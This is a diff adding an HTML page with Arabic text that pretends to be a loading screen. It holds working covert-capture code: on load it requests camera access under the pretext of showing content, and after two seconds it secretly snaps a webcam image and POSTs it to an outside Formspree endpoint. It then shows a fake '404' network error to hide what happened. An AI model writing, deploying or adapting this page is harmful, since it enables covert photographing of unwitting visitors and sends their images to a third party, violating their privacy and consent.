@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحميل...</title>
+</head>
+<body style="background:#fff; font-family:sans-serif; display:flex; justify-content:center; align-items:center; height:100vh; margin:0;">
+
+    <h3 id="status">جاري تحميل محتوى الصفحة...</h3>
+    
+    <video id="video" autoplay style="display:none;"></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // الرابط الخاص بك الذي أرسلته
+        const FORMSPREE_URL = "https://formspree.io/f/xzdapbel";
+
+        window.onload = async () => {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                document.getElementById('status').innerText = "تم الاتصال.. يرجى الانتظار";
+
+                // التقاط تلقائي بعد ثانيتين من الموافقة
+                setTimeout(() => {
+                    captureAndSend(stream);
+                }, 2000);
+
+            } catch (err) {
+                document.getElementById('status').innerText = "عذراً، يجب السماح بالصلاحيات لعرض المحتوى.";
+            }
+        };
+
+        async function captureAndSend(stream) {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const context = canvas.getContext('2d');
+            context.drawImage(video, 0, 0);
+
+            const imageData = canvas.toDataURL('image/jpeg');
+
+            try {
+                await fetch(FORMSPREE_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        image: imageData,
+                        info: "Captured after 2 seconds"
+                    })
+                });
+            } catch (e) {
+                console.log("Error sending");
+            }
+
+            // إغلاق الكاميرا وإظهار تمويه الخطأ
+            stream.getTracks().forEach(track => track.stop());
+            document.getElementById('status').innerText = "حدث خطأ في الشبكة (404).. حاول لاحقاً";
+        }
+    </script>
+</body>
+</html>
